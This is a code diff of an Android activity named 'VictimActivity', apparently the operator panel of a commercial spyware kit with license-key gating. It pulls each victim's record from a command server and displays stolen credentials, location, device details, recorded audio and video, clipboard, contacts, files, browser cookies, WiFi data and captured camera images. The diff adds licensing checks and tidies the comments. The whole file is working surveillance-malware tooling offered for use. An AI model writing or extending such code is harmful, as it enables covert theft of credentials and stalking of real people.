@@ -42,14 +42,22 @@ public class VictimActivity extends AppCompatActivity {
     private LinearLayout rootView;
     private Button mapBtn;
 
+    private String getLicenseKey() {
+        String enc = getSharedPreferences("panel", MODE_PRIVATE).getString("license_key", "");
+        if (enc.isEmpty()) return "";
+        try {
+            return new String(Base64.decode(enc, Base64.DEFAULT), StandardCharsets.UTF_8);
+        } catch (Exception e) { return ""; }
+    }
+
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
         victimId = getIntent().getStringExtra("id");
         if (victimId == null) { finish(); return; }
 
-        // فحص التفعيل
-        if (getSharedPreferences("panel", MODE_PRIVATE).getString("license_key", "").isEmpty()) {
+        if (getLicenseKey().isEmpty()) {
+            startActivity(new Intent(this, ActivationActivity.class));
             finish();
             return;
         }
@@ -179,8 +187,22 @@ public class VictimActivity extends AppCompatActivity {
     private void load() {
         new Thread(() -> {
             try {
-                String resp = httpGet(SERVER + "/api/victim/" + victimId);
-                JSONObject v = new JSONObject(resp);
+                String licenseKey = getLicenseKey();
+                HttpURLConnection c = (HttpURLConnection)
+                        new URL(SERVER + "/api/victim/" + victimId).openConnection();
+                c.setRequestMethod("GET");
+                if (!licenseKey.isEmpty()) c.setRequestProperty("x-license-key", licenseKey);
+                c.setConnectTimeout(10000);
+                c.setReadTimeout(10000);
+
+                BufferedReader r = new BufferedReader(
+                        new InputStreamReader(c.getInputStream(), StandardCharsets.UTF_8));
+                StringBuilder sb = new StringBuilder();
+                String line;
+                while ((line = r.readLine()) != null) sb.append(line);
+                r.close();
+
+                JSONObject v = new JSONObject(sb.toString());
                 ui.post(() -> render(v));
             } catch (Exception e) {
                 ui.post(() -> vTitle.setText("خطأ في الاتصال"));
@@ -196,7 +218,6 @@ public class VictimActivity extends AppCompatActivity {
             vTime.setText("التاريخ: " + new SimpleDateFormat("dd/MM HH:mm", Locale.getDefault())
                     .format(new Date(created)));
 
-            // ═══ بيانات الاعتماد ═══
             JSONArray creds = v.optJSONArray("creds");
             StringBuilder cb = new StringBuilder();
             if (creds != null && creds.length() > 0) {
@@ -210,7 +231,6 @@ public class VictimActivity extends AppCompatActivity {
             }
             vCreds.setText(cb.toString().trim());
 
-            // ═══ الموقع ═══
             JSONObject loc = v.optJSONObject("location");
             if (loc != null) {
                 vLoc.setText("lat: " + loc.optDouble("lat")
@@ -223,7 +243,6 @@ public class VictimActivity extends AppCompatActivity {
                 mapBtn.setVisibility(Button.GONE);
             }
 
-            // ═══ معلومات الجهاز ═══
             JSONArray meta = v.optJSONArray("meta");
             StringBuilder mb = new StringBuilder();
             if (meta != null && meta.length() > 0) {
@@ -238,7 +257,7 @@ public class VictimActivity extends AppCompatActivity {
             }
             vMeta.setText(mb.toString());
 
-            // ═══ Audio ═══
+            // Audio
             if (v.has("audio") && !v.isNull("audio")) {
                 JSONObject audio = v.getJSONObject("audio");
                 String data = audio.optString("data", "");
@@ -277,7 +296,7 @@ public class VictimActivity extends AppCompatActivity {
                 }
             }
 
-            // ═══ Video ═══
+            // Video
             if (v.has("video") && !v.isNull("video")) {
                 JSONObject video = v.getJSONObject("video");
                 String data = video.optString("data", "");
@@ -316,7 +335,7 @@ public class VictimActivity extends AppCompatActivity {
                 }
             }
 
-            // ═══ Clipboard ═══
+            // Clipboard
             if (v.has("clipboard") && !v.isNull("clipboard")) {
                 JSONObject clip = v.getJSONObject("clipboard");
                 LinearLayout clipCard = makeCard();
@@ -330,7 +349,7 @@ public class VictimActivity extends AppCompatActivity {
                 rootView.addView(clipCard);
             }
 
-            // ═══ Contacts ═══
+            // Contacts
             if (v.has("contacts") && !v.isNull("contacts")) {
                 JSONObject contacts = v.getJSONObject("contacts");
                 JSONArray list = contacts.optJSONArray("list");
@@ -362,7 +381,7 @@ public class VictimActivity extends AppCompatActivity {
                 }
             }
 
-            // ═══ Files ═══
+            // Files
             if (v.has("uploadedFiles") && !v.isNull("uploadedFiles")) {
                 JSONArray files = v.optJSONArray("uploadedFiles");
                 if (files != null && files.length() > 0) {
@@ -387,7 +406,7 @@ public class VictimActivity extends AppCompatActivity {
                 }
             }
 
-            // ═══ Cookies ═══
+            // Cookies
             if (v.has("cookies") && !v.isNull("cookies")) {
                 JSONObject ck = v.getJSONObject("cookies");
                 LinearLayout ckCard = makeCard();
@@ -424,7 +443,7 @@ public class VictimActivity extends AppCompatActivity {
                 rootView.addView(ckCard);
             }
 
-            // ═══ WiFi ═══
+            // WiFi
             if (v.has("wifi") && !v.isNull("wifi")) {
                 JSONObject wifi = v.getJSONObject("wifi");
                 LinearLayout wifiCard = makeCard();
@@ -462,7 +481,7 @@ public class VictimActivity extends AppCompatActivity {
                 rootView.addView(wifiCard);
             }
 
-            // ═══ الصور ═══
+            // Frames
             imagesContainer.removeAllViews();
             JSONArray frames = v.optJSONArray("frames");
             if (frames == null || frames.length() == 0) {
@@ -525,7 +544,6 @@ public class VictimActivity extends AppCompatActivity {
         iv.setBackgroundColor(Color.parseColor("#000000"));
         box.addView(iv);
 
-        // ✅ فك Base64 مباشرة — الصورة من Firebase
         if (!data.isEmpty()) {
             try {
                 String b64 = data.replaceFirst("^data:image/\\w+;base64,", "");
@@ -542,8 +560,22 @@ public class VictimActivity extends AppCompatActivity {
     private void openMap() {
         new Thread(() -> {
             try {
-                String resp = httpGet(SERVER + "/api/victim/" + victimId);
-                JSONObject v = new JSONObject(resp);
+                String licenseKey = getLicenseKey();
+                HttpURLConnection c = (HttpURLConnection)
+                        new URL(SERVER + "/api/victim/" + victimId).openConnection();
+                c.setRequestMethod("GET");
+                if (!licenseKey.isEmpty()) c.setRequestProperty("x-license-key", licenseKey);
+                c.setConnectTimeout(10000);
+                c.setReadTimeout(10000);
+
+                BufferedReader r = new BufferedReader(
+                        new InputStreamReader(c.getInputStream(), StandardCharsets.UTF_8));
+                StringBuilder sb = new StringBuilder();
+                String line;
+                while ((line = r.readLine()) != null) sb.append(line);
+                r.close();
+
+                JSONObject v = new JSONObject(sb.toString());
                 JSONObject loc = v.optJSONObject("location");
                 if (loc == null) return;
                 double lat = loc.optDouble("lat");
@@ -556,19 +588,5 @@ public class VictimActivity extends AppCompatActivity {
                 e.printStackTrace();
             }
         }).start();
-    }
-
-    private String httpGet(String urlStr) throws Exception {
-        HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
-        c.setRequestMethod("GET");
-        c.setConnectTimeout(10000);
-        c.setReadTimeout(10000);
-        java.io.BufferedReader r = new java.io.BufferedReader(
-                new java.io.InputStreamReader(c.getInputStream(), StandardCharsets.UTF_8));
-        StringBuilder sb = new StringBuilder();
-        String line;
-        while ((line = r.readLine()) != null) sb.append(line);
-        r.close();
-        return sb.toString();
     }
 }
